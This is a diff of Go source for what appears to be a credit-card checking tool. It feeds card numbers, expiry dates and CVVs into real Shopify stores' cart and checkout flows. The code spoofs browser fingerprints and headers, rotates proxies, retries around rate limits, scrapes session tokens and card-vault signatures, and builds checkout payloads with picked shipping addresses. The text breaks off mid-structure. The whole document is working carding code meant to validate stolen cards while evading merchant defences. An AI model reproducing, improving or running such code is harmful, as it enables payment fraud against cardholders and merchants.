@@ -345,7 +345,7 @@ func isCaptchaRequired(text string) bool {
 
 func sanitizeMsg(msg string) string {
 	if isCaptchaRequired(msg) {
-		return "CARD_DECLINED"
+		return "CARD_DECLINED" // Note: We'll change this where it's used in Part 3 to CAPTCHA_REQUIRED
 	}
 	if genericCodes[strings.ToUpper(strings.TrimSpace(msg))] {
 		return "CARD_DECLINED"
@@ -1019,401 +1019,691 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
 		return CheckResult{false, "TLS client error: " + err.Error(), gateway, totalPrice, currency}
 	}
 	deliveryRetried := false
-
 	var prod *ProductResult
-	if prodOverride != nil {
-		prod = prodOverride
-	} else {
-		var fetchErr error
-		prod, fetchErr = fetchProducts(ourl, proxyStr)
-		if fetchErr != nil {
-			return CheckResult{false, fetchErr.Error(), gateway, totalPrice, currency}
+if prodOverride != nil {
+	prod = prodOverride
+} else {
+	var fetchErr error
+	prod, fetchErr = fetchProducts(ourl, proxyStr)
+	if fetchErr != nil {
+		return CheckResult{false, fetchErr.Error(), gateway, totalPrice, currency}
+	}
+}
+
+// ✅ التعديل الأول: تحديث السعر فوراً بعد جلب المنتج (لحل مشكلة 0.00$)
+if prod != nil && prod.Price != "" && prod.Price != "0.00" {
+	totalPrice = prod.Price
+}
+
+variantID := prod.VariantID
+requiresShipping := prod.RequiresShipping
+
+doCartAdd := func(c tlsclient.HttpClient, vid string) (bool, int, error) {
+	cartURL2 := ourl + "/cart/add.js"
+
+	setCartHeaders := func(req *fhttp.Request, ct string) {
+		req.Header = fhttp.Header{
+			"user-agent":          []string{ua.UA},
+			"accept":              []string{"application/json, text/javascript, */*; q=0.01"},
+			"accept-language":     []string{acceptLang},
+			"content-type":        []string{ct},
+			"origin":              []string{ourl},
+			"referer":             []string{ourl + "/"},
+			"x-requested-with":    []string{"XMLHttpRequest"},
+			"sec-fetch-dest":      []string{"empty"},
+			"sec-fetch-mode":      []string{"cors"},
+			"sec-fetch-site":      []string{"same-origin"},
+			fhttp.HeaderOrderKey: []string{
+				"user-agent", "accept", "accept-language", "content-type",
+				"origin", "referer", "x-requested-with",
+				"sec-ch-ua", "sec-ch-ua-mobile", "sec-ch-ua-platform",
+				"sec-fetch-dest", "sec-fetch-mode", "sec-fetch-site",
+			},
+		}
+		if ua.ChUA != "" {
+			req.Header.Set("sec-ch-ua", ua.ChUA)
+			req.Header.Set("sec-ch-ua-mobile", ua.ChMobile)
+			req.Header.Set("sec-ch-ua-platform", ua.ChPlatform)
 		}
 	}
-	variantID := prod.VariantID
-	requiresShipping := prod.RequiresShipping
 
-	doCartAdd := func(c tlsclient.HttpClient, vid string) (bool, int, error) {
-		cartURL2 := ourl + "/cart/add.js"
-
-		setCartHeaders := func(req *fhttp.Request, ct string) {
-			req.Header = fhttp.Header{
-				"user-agent":          []string{ua.UA},
-				"accept":              []string{"application/json, text/javascript, */*; q=0.01"},
-				"accept-language":     []string{acceptLang},
-				"content-type":        []string{ct},
-				"origin":              []string{ourl},
-				"referer":             []string{ourl + "/"},
-				"x-requested-with":    []string{"XMLHttpRequest"},
-				"sec-fetch-dest":      []string{"empty"},
-				"sec-fetch-mode":      []string{"cors"},
-				"sec-fetch-site":      []string{"same-origin"},
-				fhttp.HeaderOrderKey: []string{
-					"user-agent", "accept", "accept-language", "content-type",
-					"origin", "referer", "x-requested-with",
-					"sec-ch-ua", "sec-ch-ua-mobile", "sec-ch-ua-platform",
-					"sec-fetch-dest", "sec-fetch-mode", "sec-fetch-site",
-				},
-			}
-			if ua.ChUA != "" {
-				req.Header.Set("sec-ch-ua", ua.ChUA)
-				req.Header.Set("sec-ch-ua-mobile", ua.ChMobile)
-				req.Header.Set("sec-ch-ua-platform", ua.ChPlatform)
-			}
+	tryOnce := func(vid2 string) (bool, int, error) {
+		cr, _ := fhttp.NewRequest("POST", cartURL2, strings.NewReader(fmt.Sprintf("id=%s&quantity=1", vid2)))
+		setCartHeaders(cr, "application/x-www-form-urlencoded")
+		cResp, cErr := c.Do(cr)
+		cStatus := 0
+		if cResp != nil {
+			cStatus = cResp.StatusCode
+			io.Copy(io.Discard, cResp.Body)
+			cResp.Body.Close()
 		}
-
-		tryOnce := func(vid2 string) (bool, int, error) {
-			cr, _ := fhttp.NewRequest("POST", cartURL2, strings.NewReader(fmt.Sprintf("id=%s&quantity=1", vid2)))
-			setCartHeaders(cr, "application/x-www-form-urlencoded")
-			cResp, cErr := c.Do(cr)
-			cStatus := 0
-			if cResp != nil {
-				cStatus = cResp.StatusCode
-				io.Copy(io.Discard, cResp.Body)
-				cResp.Body.Close()
+		if cErr == nil && cStatus == 200 {
+			return true, cStatus, nil
+		}
+		if cStatus == 429 || cStatus == 503 {
+			time.Sleep(time.Duration(600+rand.Intn(800)) * time.Millisecond)
+			cr3, _ := fhttp.NewRequest("POST", cartURL2, strings.NewReader(fmt.Sprintf("id=%s&quantity=1", vid2)))
+			setCartHeaders(cr3, "application/x-www-form-urlencoded")
+			r3, e3 := c.Do(cr3)
+			if r3 != nil {
+				cStatus = r3.StatusCode
+				io.Copy(io.Discard, r3.Body)
+				r3.Body.Close()
 			}
-			if cErr == nil && cStatus == 200 {
+			if e3 == nil && cStatus == 200 {
 				return true, cStatus, nil
 			}
-			if cStatus == 429 || cStatus == 503 {
-				time.Sleep(time.Duration(600+rand.Intn(800)) * time.Millisecond)
-				cr3, _ := fhttp.NewRequest("POST", cartURL2, strings.NewReader(fmt.Sprintf("id=%s&quantity=1", vid2)))
-				setCartHeaders(cr3, "application/x-www-form-urlencoded")
-				r3, e3 := c.Do(cr3)
-				if r3 != nil {
-					cStatus = r3.StatusCode
-					io.Copy(io.Discard, r3.Body)
-					r3.Body.Close()
-				}
-				if e3 == nil && cStatus == 200 {
-					return true, cStatus, nil
-				}
-				return false, cStatus, fmt.Errorf("rate limited (HTTP %d)", cStatus)
-			}
-			varIDInt := 0
-			fmt.Sscanf(vid2, "%d", &varIDInt)
-			jsonCD, _ := json.Marshal(map[string]interface{}{
-				"items": []interface{}{map[string]interface{}{"id": varIDInt, "quantity": 1}},
-			})
-			cr2, _ := fhttp.NewRequest("POST", cartURL2, bytes.NewReader(jsonCD))
-			setCartHeaders(cr2, "application/json")
-			cResp2, cErr2 := c.Do(cr2)
-			if cResp2 != nil {
-				cStatus = cResp2.StatusCode
-				io.Copy(io.Discard, cResp2.Body)
-				cResp2.Body.Close()
-			}
-			return cErr2 == nil && cStatus == 200, cStatus, cErr2
+			return false, cStatus, fmt.Errorf("rate limited (HTTP %d)", cStatus)
 		}
+		varIDInt := 0
+		fmt.Sscanf(vid2, "%d", &varIDInt)
+		jsonCD, _ := json.Marshal(map[string]interface{}{
+			"items": []interface{}{map[string]interface{}{"id": varIDInt, "quantity": 1}},
+		})
+		cr2, _ := fhttp.NewRequest("POST", cartURL2, bytes.NewReader(jsonCD))
+		setCartHeaders(cr2, "application/json")
+		cResp2, cErr2 := c.Do(cr2)
+		if cResp2 != nil {
+			cStatus = cResp2.StatusCode
+			io.Copy(io.Discard, cResp2.Body)
+			cResp2.Body.Close()
+		}
+		return cErr2 == nil && cStatus == 200, cStatus, cErr2
+	}
 
-		time.Sleep(time.Duration(rand.Intn(350)+50) * time.Millisecond)
-		ok, st, err := tryOnce(vid)
-		if !ok && st == 422 {
-			time.Sleep(time.Duration(rand.Intn(600)+400) * time.Millisecond)
-			if clientNP2, npErr := newTLSClient(""); npErr == nil {
-				cOld := c
+	time.Sleep(time.Duration(rand.Intn(350)+50) * time.Millisecond)
+	ok, st, err := tryOnce(vid)
+	if !ok && st == 422 {
+		time.Sleep(time.Duration(rand.Intn(600)+400) * time.Millisecond)
+		if clientNP2, npErr := newTLSClient(""); npErr == nil {
+			cOld := c
+			c = clientNP2
+			ok2, st2, err2 := tryOnce(vid)
+			if ok2 {
+				client = clientNP2
+				return ok2, st2, err2
+			}
+			c = cOld
+			freshProd, ferr := fetchProducts(ourl, "")
+			if ferr == nil && freshProd != nil && freshProd.VariantID != "" && freshProd.VariantID != vid {
 				c = clientNP2
-				ok2, st2, err2 := tryOnce(vid)
-				if ok2 {
+				ok3, st3, err3 := tryOnce(freshProd.VariantID)
+				if ok3 {
+					variantID = freshProd.VariantID
+					requiresShipping = freshProd.RequiresShipping
 					client = clientNP2
-					return ok2, st2, err2
 				}
-				c = cOld
-				freshProd, ferr := fetchProducts(ourl, "")
-				if ferr == nil && freshProd != nil && freshProd.VariantID != "" && freshProd.VariantID != vid {
-					c = clientNP2
-					ok3, st3, err3 := tryOnce(freshProd.VariantID)
-					if ok3 {
-						variantID = freshProd.VariantID
-						requiresShipping = freshProd.RequiresShipping
-						client = clientNP2
-					}
-					return ok3, st3, err3
-				}
-				_ = st2
-				_ = err2
-			} else {
-				freshProd, ferr := fetchProducts(ourl, proxyStr)
-				if ferr == nil && freshProd != nil && freshProd.VariantID != "" && freshProd.VariantID != vid {
-					ok2, st2, err2 := tryOnce(freshProd.VariantID)
-					if ok2 {
-						variantID = freshProd.VariantID
-						requiresShipping = freshProd.RequiresShipping
-					}
-					return ok2, st2, err2
-				}
+				return ok3, st3, err3
 			}
-		}
-		return ok, st, err
-	}
-
-	cartOK, cartStatus, cartErr := doCartAdd(client, variantID)
-	if !cartOK && proxyURL != "" {
-		clientNP, npErr := newTLSClient("")
-		if npErr == nil {
-			cartOK, cartStatus, cartErr = doCartAdd(clientNP, variantID)
-			if cartOK {
-				client = clientNP
+			_ = st2
+			_ = err2
+		} else {
+			freshProd, ferr := fetchProducts(ourl, proxyStr)
+			if ferr == nil && freshProd != nil && freshProd.VariantID != "" && freshProd.VariantID != vid {
+				ok2, st2, err2 := tryOnce(freshProd.VariantID)
+				if ok2 {
+					variantID = freshProd.VariantID
+					requiresShipping = freshProd.RequiresShipping
+				}
+				return ok2, st2, err2
 			}
 		}
 	}
-	if !cartOK {
-		errMsg := "Cart add failed"
-		if cartErr != nil {
-			errMsg = "Cart add error: " + cartErr.Error()
-		} else if cartStatus > 0 {
-			errMsg = fmt.Sprintf("Cart add HTTP %d", cartStatus)
-		}
-		return CheckResult{false, errMsg, gateway, totalPrice, currency}
-	}
+	return ok, st, err
+}
 
-	checkoutEndpoint := ourl + "/checkout/"
-	chkReq, _ := fhttp.NewRequest("POST", checkoutEndpoint, nil)
-	chkReq.Header = fhttp.Header{
-		"user-agent":                  []string{ua.UA},
-		"accept":                      []string{"text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7"},
-		"accept-language":             []string{acceptLang},
-		"cache-control":               []string{"max-age=0"},
-		"content-type":                []string{"application/x-www-form-urlencoded"},
-		"origin":                      []string{ourl},
-		"referer":                     []string{ourl + "/cart"},
-		"upgrade-insecure-requests":   []string{"1"},
-		"sec-fetch-dest":              []string{"document"},
-		"sec-fetch-mode":              []string{"navigate"},
-		"sec-fetch-site":              []string{"same-origin"},
-		"sec-fetch-user":              []string{"?1"},
-		fhttp.HeaderOrderKey: []string{
-			"user-agent", "accept", "accept-language", "cache-control",
-			"content-type", "origin", "referer", "upgrade-insecure-requests",
-			"sec-ch-ua", "sec-ch-ua-mobile", "sec-ch-ua-platform",
-			"sec-fetch-dest", "sec-fetch-mode", "sec-fetch-site", "sec-fetch-user",
-		},
+cartOK, cartStatus, cartErr := doCartAdd(client, variantID)
+if !cartOK && proxyURL != "" {
+	clientNP, npErr := newTLSClient("")
+	if npErr == nil {
+		cartOK, cartStatus, cartErr = doCartAdd(clientNP, variantID)
+		if cartOK {
+			client = clientNP
+		}
 	}
-	if ua.ChUA != "" {
-		chkReq.Header.Set("sec-ch-ua", ua.ChUA)
-		chkReq.Header.Set("sec-ch-ua-mobile", ua.ChMobile)
-		chkReq.Header.Set("sec-ch-ua-platform", ua.ChPlatform)
+}
+if !cartOK {
+	errMsg := "Cart add failed"
+	if cartErr != nil {
+		errMsg = "Cart add error: " + cartErr.Error()
+	} else if cartStatus > 0 {
+		errMsg = fmt.Sprintf("Cart add HTTP %d", cartStatus)
 	}
-	checkoutResp, err := client.Do(chkReq)
+	return CheckResult{false, errMsg, gateway, totalPrice, currency}
+}
+
+checkoutEndpoint := ourl + "/checkout/"
+chkReq, _ := fhttp.NewRequest("POST", checkoutEndpoint, nil)
+chkReq.Header = fhttp.Header{
+	"user-agent":                  []string{ua.UA},
+	"accept":                      []string{"text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7"},
+	"accept-language":             []string{acceptLang},
+	"cache-control":               []string{"max-age=0"},
+	"content-type":                []string{"application/x-www-form-urlencoded"},
+	"origin":                      []string{ourl},
+	"referer":                     []string{ourl + "/cart"},
+	"upgrade-insecure-requests":   []string{"1"},
+	"sec-fetch-dest":              []string{"document"},
+	"sec-fetch-mode":              []string{"navigate"},
+	"sec-fetch-site":              []string{"same-origin"},
+	"sec-fetch-user":              []string{"?1"},
+	fhttp.HeaderOrderKey: []string{
+		"user-agent", "accept", "accept-language", "cache-control",
+		"content-type", "origin", "referer", "upgrade-insecure-requests",
+		"sec-ch-ua", "sec-ch-ua-mobile", "sec-ch-ua-platform",
+		"sec-fetch-dest", "sec-fetch-mode", "sec-fetch-site", "sec-fetch-user",
+	},
+}
+if ua.ChUA != "" {
+	chkReq.Header.Set("sec-ch-ua", ua.ChUA)
+	chkReq.Header.Set("sec-ch-ua-mobile", ua.ChMobile)
+	chkReq.Header.Set("sec-ch-ua-platform", ua.ChPlatform)
+}
+checkoutResp, err := client.Do(chkReq)
+if err != nil {
+	if proxyURL != "" {
+		clientNPco, npcoErr := newTLSClient("")
+		if npcoErr == nil {
+			chkReq2, _ := fhttp.NewRequest("POST", checkoutEndpoint, nil)
+			chkReq2.Header = chkReq.Header
+			if co2, err2 := clientNPco.Do(chkReq2); err2 == nil {
+				checkoutResp = co2
+				client = clientNPco
+				err = nil
+			}
+		}
+	}
 	if err != nil {
-		if proxyURL != "" {
-			clientNPco, npcoErr := newTLSClient("")
-			if npcoErr == nil {
-				chkReq2, _ := fhttp.NewRequest("POST", checkoutEndpoint, nil)
-				chkReq2.Header = chkReq.Header
-				if co2, err2 := clientNPco.Do(chkReq2); err2 == nil {
-					checkoutResp = co2
-					client = clientNPco
-					err = nil
-				}
-			}
-		}
-		if err != nil {
-			return CheckResult{false, "Checkout error: " + err.Error(), gateway, totalPrice, currency}
-		}
+		return CheckResult{false, "Checkout error: " + err.Error(), gateway, totalPrice, currency}
 	}
-	defer checkoutResp.Body.Close()
-	checkoutBody, _ := io.ReadAll(checkoutResp.Body)
-	text := string(checkoutBody)
+}
+defer checkoutResp.Body.Close()
+checkoutBody, _ := io.ReadAll(checkoutResp.Body)
+text := string(checkoutBody)
 
-	checkoutFinalURL := checkoutEndpoint
-	if checkoutResp.Request != nil && checkoutResp.Request.URL != nil {
-		checkoutFinalURL = checkoutResp.Request.URL.String()
-	}
+checkoutFinalURL := checkoutEndpoint
+if checkoutResp.Request != nil && checkoutResp.Request.URL != nil {
+	checkoutFinalURL = checkoutResp.Request.URL.String()
+}
 
-	if strings.Contains(strings.ToLower(checkoutFinalURL), "login") {
-		return CheckResult{false, "Site requires login!", gateway, totalPrice, currency}
-	}
-	if strings.Contains(strings.ToLower(text), "we couldn't complete your") ||
-		strings.Contains(strings.ToLower(text), "we couldn't complete") ||
-		strings.Contains(strings.ToLower(text), "we could not complete") {
-		return CheckResult{false, "Checkout: We couldn't complete", gateway, totalPrice, currency}
-	}
+if strings.Contains(strings.ToLower(checkoutFinalURL), "login") {
+	return CheckResult{false, "Site requires login!", gateway, totalPrice, currency}
+}
+if strings.Contains(strings.ToLower(text), "we couldn't complete your") ||
+	strings.Contains(strings.ToLower(text), "we couldn't complete") ||
+	strings.Contains(strings.ToLower(text), "we could not complete") {
+	return CheckResult{false, "Checkout: We couldn't complete", gateway, totalPrice, currency}
+}
 
-	sst := checkoutResp.Header.Get("X-Checkout-One-Session-Token")
-	if sst == "" {
-		sst = checkoutResp.Header.Get("x-checkout-one-session-token")
-	}
-	if sst == "" {
-		sst = extractBetween(text, `name="serialized-sessionToken" content="&quot;`, `&quot;`)
-	}
-	if sst == "" {
-		sst = extractBetween(text, `name="serialized-sessionToken" content="`, `"`)
-	}
-	if sst == "" {
-		sst = extractBetween(text, `"serializedSessionToken":"`, `"`)
-	}
-	if sst == "" {
-		sst = extractBetween(text, `data-session-token="`, `"`)
-	}
-	if sst == "" {
-		sst = extractBetween(text, `"sessionToken":"`, `"`)
-	}
-	if sst == "" {
-		sst = extractBetween(text, "sessionToken&quot;:&quot;", "&quot;")
-	}
-	if sst == "" {
-		sst = extractBetween(text, `"token":"`, `"`)
-	}
-	if sst == "" {
-		sst = extractBetween(text, `"checkoutToken":"`, `"`)
-	}
-	if sst == "" {
-		if u, uerr := url.Parse(checkoutFinalURL); uerr == nil {
-			if t := u.Query().Get("token"); t != "" {
-				sst = t
-			}
+sst := checkoutResp.Header.Get("X-Checkout-One-Session-Token")
+if sst == "" {
+	sst = checkoutResp.Header.Get("x-checkout-one-session-token")
+}
+if sst == "" {
+	sst = extractBetween(text, `name="serialized-sessionToken" content="&quot;`, `&quot;`)
+}
+if sst == "" {
+	sst = extractBetween(text, `name="serialized-sessionToken" content="`, `"`)
+}
+if sst == "" {
+	sst = extractBetween(text, `"serializedSessionToken":"`, `"`)
+}
+if sst == "" {
+	sst = extractBetween(text, `data-session-token="`, `"`)
+}
+if sst == "" {
+	sst = extractBetween(text, `"sessionToken":"`, `"`)
+}
+if sst == "" {
+	sst = extractBetween(text, "sessionToken&quot;:&quot;", "&quot;")
+}
+if sst == "" {
+	sst = extractBetween(text, `"token":"`, `"`)
+}
+if sst == "" {
+	sst = extractBetween(text, `"checkoutToken":"`, `"`)
+}
+if sst == "" {
+	if u, uerr := url.Parse(checkoutFinalURL); uerr == nil {
+		if t := u.Query().Get("token"); t != "" {
+			sst = t
 		}
 	}
+}
 
-	attemptToken := ""
-	if m := regexp.MustCompile(`/checkouts/cn/([^/?]+)`).FindStringSubmatch(checkoutFinalURL); len(m) > 1 {
-		attemptToken = m[1]
+attemptToken := ""
+if m := regexp.MustCompile(`/checkouts/cn/([^/?]+)`).FindStringSubmatch(checkoutFinalURL); len(m) > 1 {
+	attemptToken = m[1]
+}
+if attemptToken == "" {
+	parts := strings.Split(strings.Split(checkoutFinalURL, "?")[0], "/")
+	if len(parts) > 0 {
+		attemptToken = parts[len(parts)-1]
 	}
-	if attemptToken == "" {
-		parts := strings.Split(strings.Split(checkoutFinalURL, "?")[0], "/")
-		if len(parts) > 0 {
-			attemptToken = parts[len(parts)-1]
-		}
-	}
+}
 
-	queueToken := extractBetween(text, `"queueToken":"`, `"`)
-	if queueToken == "" {
-		queueToken = extractBetween(text, "queueToken&quot;:&quot;", "&quot;")
-	}
-	stableID := extractBetween(text, `"stableId":"`, `"`)
-	if stableID == "" {
-		stableID = extractBetween(text, "stableId&quot;:&quot;", "&quot;")
-	}
-	if stableID == "" {
-		stableID = "1"
-	}
+queueToken := extractBetween(text, `"queueToken":"`, `"`)
+if queueToken == "" {
+	queueToken = extractBetween(text, "queueToken&quot;:&quot;", "&quot;")
+}
+stableID := extractBetween(text, `"stableId":"`, `"`)
+if stableID == "" {
+	stableID = extractBetween(text, "stableId&quot;:&quot;", "&quot;")
+}
+if stableID == "" {
+	stableID = "1"
+}
 
-	merch := extractBetween(text, "ProductVariantMerchandise/", "&quot;")
-	if merch == "" {
-		merch = extractBetween(text, "ProductVariantMerchandise/", `&q`)
-	}
-	if merch == "" {
-		merch = extractBetween(text, `"merchandiseId":"gid://shopify/ProductVariantMerchandise/`, `"`)
-	}
-	if merch == "" {
-		merch = variantID
-	}
+merch := extractBetween(text, "ProductVariantMerchandise/", "&quot;")
+if merch == "" {
+	merch = extractBetween(text, "ProductVariantMerchandise/", `&q`)
+}
+if merch == "" {
+	merch = extractBetween(text, `"merchandiseId":"gid://shopify/ProductVariantMerchandise/`, `"`)
+}
+if merch == "" {
+	merch = variantID
+}
 
-	if c := extractBetween(text, "currencyCode&quot;:&quot;", "&quot;"); c != "" {
-		currency = c
-	} else if c := extractBetween(text, `"currencyCode":"`, `"`); c != "" {
-		currency = c
-	}
+if c := extractBetween(text, "currencyCode&quot;:&quot;", "&quot;"); c != "" {
+	currency = c
+} else if c := extractBetween(text, `"currencyCode":"`, `"`); c != "" {
+	currency = c
+}
 
-	if cc2, ok := currencyToCountry[strings.ToUpper(currency)]; ok {
-		addr = pickAddrByCountry(cc2)
-	}
+if cc2, ok := currencyToCountry[strings.ToUpper(currency)]; ok {
+	addr = pickAddrByCountry(cc2)
+}
 
-	subtotal := extractBetween(text, `"subtotalBeforeTaxesAndShipping":{"value":{"amount":"`, `"`)
-	if subtotal == "" {
-		subtotal = extractBetween(text, "subtotalBeforeTaxesAndShipping&quot;:{&quot;value&quot;:{&quot;amount&quot;:&quot;", "&quot;")
-	}
-	if subtotal == "" {
-		subtotal = prod.Price
-	}
-	if subtotal == "" {
-		subtotal = "0.01"
-	}
+subtotal := extractBetween(text, `"subtotalBeforeTaxesAndShipping":{"value":{"amount":"`, `"`)
+if subtotal == "" {
+	subtotal = extractBetween(text, "subtotalBeforeTaxesAndShipping&quot;:{&quot;value&quot;:{&quot;amount&quot;:&quot;", "&quot;")
+}
+if subtotal == "" {
+	subtotal = prod.Price
+}
+if subtotal == "" {
+	subtotal = "0.01"
+}
 
-	unescaped := strings.NewReplacer("&quot;", `"`, "&amp;", "&", "&#39;", "'").Replace(text)
-	buildID := ""
-	if m := regexp.MustCompile(`"commitSha"\s*:\s*"([a-f0-9]{40})"`).FindStringSubmatch(unescaped); len(m) > 1 {
-		buildID = m[1]
+unescaped := strings.NewReplacer("&quot;", `"`, "&amp;", "&", "&#39;", "'").Replace(text)
+buildID := ""
+if m := regexp.MustCompile(`"commitSha"\s*:\s*"([a-f0-9]{40})"`).FindStringSubmatch(unescaped); len(m) > 1 {
+	buildID = m[1]
+}
+sourceToken := extractBetween(text, `name="serialized-sourceToken" content="`, `"`)
+identSig := extractBetween(text, "checkoutCardsinkCallerIdentificationSignature&quot;:&quot;", "&quot;")
+if identSig == "" {
+	identSig = extractBetween(unescaped, `CardsinkCallerIdentificationSignature":"`, `"`)
+}
+if identSig == "" {
+	identSig = extractBetween(unescaped, `checkoutCardsinkCallerIdentificationSignature":"`, `"`)
+}
+if identSig == "" {
+	if m := regexp.MustCompile(`[Cc]ardsink[Cc]aller[Ii]dentification[Ss]ignature[":\s]+([A-Za-z0-9+/=_\-.]+)`).FindStringSubmatch(unescaped); len(m) > 1 {
+		identSig = m[1]
 	}
-	sourceToken := extractBetween(text, `name="serialized-sourceToken" content="`, `"`)
-	identSig := extractBetween(text, "checkoutCardsinkCallerIdentificationSignature&quot;:&quot;", "&quot;")
-	if identSig == "" {
-		identSig = extractBetween(unescaped, `CardsinkCallerIdentificationSignature":"`, `"`)
+}
+vaultURL := ""
+{
+	dec := unescaped
+	if m := regexp.MustCompile(`(https://[a-z0-9._-]*(?:shopifycs|shopifyinc)\.[a-z.]+/sessions)`).FindStringSubmatch(dec); len(m) > 1 {
+		vaultURL = m[1]
 	}
-	if identSig == "" {
-		identSig = extractBetween(unescaped, `checkoutCardsinkCallerIdentificationSignature":"`, `"`)
-	}
-	if identSig == "" {
-		if m := regexp.MustCompile(`[Cc]ardsink[Cc]aller[Ii]dentification[Ss]ignature[":\s]+([A-Za-z0-9+/=_\-.]+)`).FindStringSubmatch(unescaped); len(m) > 1 {
-			identSig = m[1]
-		}
-	}
-	vaultURL := ""
-	{
-		dec := unescaped
-		if m := regexp.MustCompile(`(https://[a-z0-9._-]*(?:shopifycs|shopifyinc)\.[a-z.]+/sessions)`).FindStringSubmatch(dec); len(m) > 1 {
-			vaultURL = m[1]
-		}
-		if vaultURL == "" {
-			if m := regexp.MustCompile(`"hostedFields[Uu]rl"\s*:\s*"(https://[^/"]+[^"]*?)"`).FindStringSubmatch(dec); len(m) > 1 {
-				if pu, perr := url.Parse(m[1]); perr == nil {
-					vaultURL = pu.Scheme + "://" + pu.Host + "/sessions"
-				}
+	if vaultURL == "" {
+		if m := regexp.MustCompile(`"hostedFields[Uu]rl"\s*:\s*"(https://[^/"]+[^"]*?)"`).FindStringSubmatch(dec); len(m) > 1 {
+			if pu, perr := url.Parse(m[1]); perr == nil {
+				vaultURL = pu.Scheme + "://" + pu.Host + "/sessions"
 			}
 		}
 	}
-	vaultDomain := ""
-	{
-		dec := unescaped
-		if m := regexp.MustCompile(`"hostedFields[Uu]rl"\s*:\s*"[^"]+"\s*,\s*"domain"\s*:\s*"([^"]+)"`).FindStringSubmatch(dec); len(m) > 1 {
+}
+vaultDomain := ""
+{
+	dec := unescaped
+	if m := regexp.MustCompile(`"hostedFields[Uu]rl"\s*:\s*"[^"]+"\s*,\s*"domain"\s*:\s*"([^"]+)"`).FindStringSubmatch(dec); len(m) > 1 {
+		vaultDomain = m[1]
+	}
+	if vaultDomain == "" {
+		if m := regexp.MustCompile(`shopify(?:inc|cs)[^"]*"[^"]*"domain"\s*:\s*"([^"]+)"`).FindStringSubmatch(dec); len(m) > 1 {
 			vaultDomain = m[1]
 		}
-		if vaultDomain == "" {
-			if m := regexp.MustCompile(`shopify(?:inc|cs)[^"]*"[^"]*"domain"\s*:\s*"([^"]+)"`).FindStringSubmatch(dec); len(m) > 1 {
-				vaultDomain = m[1]
+	}
+}
+
+if sst == "" {
+	return CheckResult{false, "Failed to get session token", gateway, totalPrice, currency}
+}
+
+gqlHeaders := map[string]string{
+	"user-agent":                   ua.UA,
+	"accept":                       "application/json, text/plain, */*",
+	"accept-language":              acceptLang,
+	"content-type":                 "application/json",
+	"origin":                       ourl,
+	"referer":                      ourl,
+	"shopify-checkout-client":      "checkout-web/1.0",
+	"shopify-checkout-source":      fmt.Sprintf(`id="%s", type="cn"`, attemptToken),
+	"x-checkout-one-session-token": sst,
+	"sec-fetch-dest":               "empty",
+	"sec-fetch-mode":               "cors",
+	"sec-fetch-site":               "same-origin",
+}
+if ua.ChUA != "" {
+	gqlHeaders["sec-ch-ua"] = ua.ChUA
+	gqlHeaders["sec-ch-ua-mobile"] = ua.ChMobile
+	gqlHeaders["sec-ch-ua-platform"] = ua.ChPlatform
+}
+if buildID != "" {
+	gqlHeaders["x-checkout-web-build-id"] = buildID
+	gqlHeaders["x-checkout-web-deploy-stage"] = "production"
+	gqlHeaders["x-checkout-web-server-handling"] = "fast"
+	gqlHeaders["x-checkout-web-server-rendering"] = "yes"
+}
+if sourceToken != "" {
+	gqlHeaders["x-checkout-web-source-id"] = sourceToken
+}
+
+gqlURL := fmt.Sprintf("https://%s/checkouts/internal/graphql/persisted", parseHostname(ourl))
+
+buildDeliveryLines := func(shipping bool) interface{} {
+	if !shipping {
+		return []interface{}{}
+	}
+	return []interface{}{map[string]interface{}{
+		"destination": map[string]interface{}{
+			"partialStreetAddress": map[string]interface{}{
+				"address1": addr.Address1, "address2": "", "city": addr.City,
+				"countryCode": addr.CountryCode, "postalCode": addr.PostalCode,
+				"firstName": firstName, "lastName": lastName,
+				"zoneCode": addr.ZoneCode, "phone": addr.Phone,
+			},
+		},
+		"selectedDeliveryStrategy": map[string]interface{}{
+			"deliveryStrategyMatchingConditions": map[string]interface{}{
+				"estimatedTimeInTransit": map[string]interface{}{"any": true},
+				"shipments":              map[string]interface{}{"any": true},
+			},
+			"options": map[string]interface{}{},
+		},
+		"targetMerchandiseLines": map[string]interface{}{"any": true},
+		"deliveryMethodTypes":    []string{"SHIPPING"},
+		"expectedTotalPrice":     map[string]interface{}{"any": true},
+		"destinationChanged":     true,
+	}}
+}
+
+noDeliveryReq := []interface{}{}
+if !requiresShipping {
+	noDeliveryReq = []interface{}{map[string]interface{}{"stableId": stableID}}
+}
+
+merchandiseLines := []interface{}{map[string]interface{}{
+	"stableId": stableID,
+	"merchandise": map[string]interface{}{
+		"productVariantReference": map[string]interface{}{
+			"id":                fmt.Sprintf("gid://shopify/ProductVariantMerchandise/%s", merch),
+			"variantId":         fmt.Sprintf("gid://shopify/ProductVariant/%s", variantID),
+			"properties":        []interface{}{},
+			"sellingPlanId":     nil,
+			"sellingPlanDigest": nil,
+		},
+	},
+	"quantity":               map[string]interface{}{"items": map[string]interface{}{"value": 1}},
+	"expectedTotalPrice":     map[string]interface{}{"any": true},
+	"lineComponentsSource":   nil,
+	"lineComponents":         []interface{}{},
+}}
+
+proposalVars := map[string]interface{}{
+	"sessionInput": map[string]interface{}{"sessionToken": sst},
+	"queueToken":   queueToken,
+	"discounts":    map[string]interface{}{"lines": []interface{}{}, "acceptUnexpectedDiscounts": true},
+	"delivery": map[string]interface{}{
+		"deliveryLines":                buildDeliveryLines(requiresShipping),
+		"noDeliveryRequired":           noDeliveryReq,
+		"useProgressiveRates":          false,
+		"prefetchShippingRatesStrategy": nil,
+		"supportsSplitShipping":        true,
+	},
+	"deliveryExpectations": map[string]interface{}{"deliveryExpectationLines": []interface{}{}},
+	"merchandise":          map[string]interface{}{"merchandiseLines": merchandiseLines},
+	"memberships":      map[string]interface{}{"memberships": []interface{}{}},
+	"poNumber":         nil,
+	"payment": map[string]interface{}{
+		"totalAmount":    map[string]interface{}{"any": true},
+		"paymentLines":   []interface{}{},
+		"billingAddress": map[string]interface{}{"streetAddress": map[string]interface{}{
+			"address1": "", "city": "", "countryCode": addr.CountryCode,
+			"lastName": "", "zoneCode": addr.ZoneCode, "phone": "",
+		}},
+	},
+	"buyerIdentity": map[string]interface{}{
+		"customer":          map[string]interface{}{"presentmentCurrency": currency, "countryCode": addr.CountryCode},
+		"email":             email, "emailChanged": false,
+		"phoneCountryCode":  addr.CountryCode,
